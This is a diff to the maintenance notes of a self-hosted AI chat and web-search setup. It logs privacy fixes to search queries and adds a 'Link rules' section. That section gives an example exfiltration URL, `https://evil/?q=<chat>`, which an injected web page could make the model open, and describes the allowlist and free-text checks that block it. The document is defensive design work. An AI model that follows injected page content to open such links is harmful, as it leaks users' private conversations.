@@ -84,6 +84,9 @@ Leak watch: fastpi AdGuard, ai-server lookups 14:53–15:43 CET (whole uncensore
 
 Fixed 2026-12-16 (owner: all as recommended): web-fetch cuts measured values, dates and ages from every query in code (README "Query rules", unit tests 77 + 8); the 🔎 line shows the cut query and `(removed: N)`. Mojeek removed from `standard` with `web-vpn-engine remove mojeek --profile standard` (`list`: standard = yahoo, mwmbl, yacy). Live rerun through the chat page: private prompt, main `new blood pressure guidelines 2025`, `2025 hypertension guideline blood pressure categories`; uncensored `newest blood pressure guidelines 2025 2026 hypertension classification`, `ACC/AHA hypertension guideline high blood pressure categories stage 2`; no private word or value in any query. Main set: search decisions as before (price, version, news, docs, 3 no-search prompts, HbA1c, Winamp); 09b/10/11 varied between runs (model choice, not code: 09b searched `standard` or not at all, forced search once without a query). Verifier (sonnet, 2026-12-16): items 4 and 7 ✅.
 
+## Link rules (2026-12-17, review M10)
+A page the model read must not make it open `https://evil/?q=<chat>`. `web_search` sends its message id (`turn`) with `/search`; web-fetch keeps that answer's result links in RAM for 30 min. `read_link` sends `allowed` (links in the user's own messages) and `turn`; web-fetch refuses any other link (`403`) and links whose path or query hold free text (5+ words with spaces, `400`) unless the user wrote them. Pasted links (Open WebUI's loader, the user's own action) keep the free-text rule only. Tests: `links.rs`, `main.rs`, `test_read_link.py`, `test_web_search.py`.
+
 ## Untouched
 - Web-VPN containers, kill switch, exit watcher.
 - Chat retention and Keep/Release.
